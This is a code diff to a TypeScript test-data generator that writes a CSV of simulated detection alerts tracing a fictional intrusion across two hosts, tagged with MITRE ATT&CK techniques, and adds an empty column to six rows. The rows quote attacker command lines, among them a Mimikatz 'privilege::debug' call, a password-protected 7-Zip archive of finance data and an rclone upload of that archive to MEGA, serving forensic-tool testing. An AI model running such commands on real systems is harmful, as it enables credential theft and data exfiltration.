@@ -101,12 +101,12 @@ export function makeEdgeData(dir: string) {
   const col = [
     CSV_HEAD,
     '2024-02-10 08:01:12.120 +01:00,Phishing Attachment Opened (Office Child Process),high,FIN-WS07,Microsoft-Windows-Sysmon/Operational,1,5001,ParentImage: WINWORD.EXE ¦ Image: powershell.exe,User: CORP\\l.meyer,InitAccess ¦ Exec,T1566.001 ¦ T1059.001,office_child.yml,C:\\evidence\\FIN-WS07\\Sysmon.evtx',
-    '2024-02-10 08:03:40.500 +01:00,Scheduled Task Created,high,FIN-WS07,Security,4698,5002,TaskName: \\Updater ¦ User: CORP\\l.meyer,Persis,T1053.005,schtask.yml,C:\\evidence\\FIN-WS07\\Security.evtx',
-    '2024-02-10 08:20:02.000 +01:00,Mimikatz Use,critical,FIN-WS07,Security,4688,5003,Cmdline: m.exe privilege::debug,CredAccess,T1003.001,mimikatz.yml,C:\\evidence\\FIN-WS07\\Security.evtx',
-    '2024-02-10 09:15:30.250 +01:00,Logon Type 10 (RDP) from Internal Host,medium,FIN-SRV02,Security,4624,9001,TgtUser: CORP\\adm-l.meyer ¦ SrcIP: 10.20.30.47 ¦ LogonType: 10,LatMov,T1021.001,rdp.yml,C:\\evidence\\FIN-SRV02\\Security.evtx',
-    '2024-02-10 09:42:11.000 +01:00,Large Archive Created With 7-Zip,high,FIN-SRV02,Microsoft-Windows-Sysmon/Operational,1,9002,Cmdline: 7z.exe a -p c:\\temp\\x.7z d:\\finance,Collect,T1560.001,archive.yml,C:\\evidence\\FIN-SRV02\\Sysmon.evtx',
-    '2024-02-10 09:55:48.000 +01:00,Rclone Upload To Cloud Storage,critical,FIN-SRV02,Microsoft-Windows-Sysmon/Operational,1,9003,Cmdline: rclone copy c:\\temp\\x.7z mega:,Exfil,T1567.002,rclone.yml,C:\\evidence\\FIN-SRV02\\Sysmon.evtx',
-    '2024-02-10 10:02:00.000 +01:00,Security Log Cleared,high,FIN-SRV02,Security,1102,9004,SubjectUserName: adm-l.meyer,Evas,T1070.001,logclear.yml,C:\\evidence\\FIN-SRV02\\Security.evtx',
+    '2024-02-10 08:03:40.500 +01:00,Scheduled Task Created,high,FIN-WS07,Security,4698,5002,TaskName: \\Updater ¦ User: CORP\\l.meyer,-,Persis,T1053.005,schtask.yml,C:\\evidence\\FIN-WS07\\Security.evtx',
+    '2024-02-10 08:20:02.000 +01:00,Mimikatz Use,critical,FIN-WS07,Security,4688,5003,Cmdline: m.exe privilege::debug,-,CredAccess,T1003.001,mimikatz.yml,C:\\evidence\\FIN-WS07\\Security.evtx',
+    '2024-02-10 09:15:30.250 +01:00,Logon Type 10 (RDP) from Internal Host,medium,FIN-SRV02,Security,4624,9001,TgtUser: CORP\\adm-l.meyer ¦ SrcIP: 10.20.30.47 ¦ LogonType: 10,-,LatMov,T1021.001,rdp.yml,C:\\evidence\\FIN-SRV02\\Security.evtx',
+    '2024-02-10 09:42:11.000 +01:00,Large Archive Created With 7-Zip,high,FIN-SRV02,Microsoft-Windows-Sysmon/Operational,1,9002,Cmdline: 7z.exe a -p c:\\temp\\x.7z d:\\finance,-,Collect,T1560.001,archive.yml,C:\\evidence\\FIN-SRV02\\Sysmon.evtx',
+    '2024-02-10 09:55:48.000 +01:00,Rclone Upload To Cloud Storage,critical,FIN-SRV02,Microsoft-Windows-Sysmon/Operational,1,9003,Cmdline: rclone copy c:\\temp\\x.7z mega:,-,Exfil,T1567.002,rclone.yml,C:\\evidence\\FIN-SRV02\\Sysmon.evtx',
+    '2024-02-10 10:02:00.000 +01:00,Security Log Cleared,high,FIN-SRV02,Security,1102,9004,SubjectUserName: adm-l.meyer,-,Evas,T1070.001,logclear.yml,C:\\evidence\\FIN-SRV02\\Security.evtx',
   ];
   w(EDGE_FILES.colleague, col.join('\r\n') + '\r\n');
 }
